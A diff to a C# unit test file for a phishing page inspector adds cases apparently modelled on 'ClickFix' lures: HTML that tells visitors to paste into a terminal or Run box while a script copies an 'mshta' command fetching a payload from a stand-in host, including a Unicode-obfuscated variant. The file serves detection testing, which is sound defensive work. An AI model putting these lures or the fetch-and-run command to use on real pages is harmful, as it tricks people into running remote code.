@@ -123,6 +123,10 @@ public sealed class PhishingInspectorTests
     [InlineData("<title>Intranet</title><form action='/session'><input type=password>", ThreatVerdict.Benign, "The page asks for a password.")]
     [InlineData("<title>Microsoft results beat expectations</title><p>News</p>", ThreatVerdict.Benign, "The page is titled")]
     [InlineData("<title>Excel tips from Microsoft fans</title><input type=password>", ThreatVerdict.Benign, "names 'microsoft' in its title")]
+    [InlineData("<p>Press <b>&#120298;&#120310;&#120315;</b> + X, choose Terminal and press Ctrl + V</p><script>navigator.clipboard.writeText('mshta https://x.example/a')</script>", ThreatVerdict.Malicious, "ClickFix")]
+    [InlineData("<p>Open File Explorer, press Alt + D and paste the path</p><script>navigator.clipboard.writeText('mshta https://x.example/a')</script>", ThreatVerdict.Malicious, "ClickFix")]
+    [InlineData("<p>Please ver&shy;ify that you are human</p><script>navigator.clipboard.writeText('mshta https://x.example/a')</script>", ThreatVerdict.Malicious, "ClickFix")]
+    [InlineData("<p>Press Windows + R, type regedit and press Enter. Then run this in a terminal.</p><code>powershell Get-Date</code><script>navigator.clipboard.writeText(code)</script>", ThreatVerdict.Suspicious, "Instructions for computers")]
     [InlineData("<title>Docs</title><p>Run <code>powershell Get-Date</code> to see the time of your computer in the format of your country.</p><script>navigator.clipboard.writeText(code)</script>", ThreatVerdict.Benign, "The page is titled")]
     public async Task Page_IsJudgedByWhatItDoesToItsVisitor(string html, ThreatVerdict expected, string finding)
     {
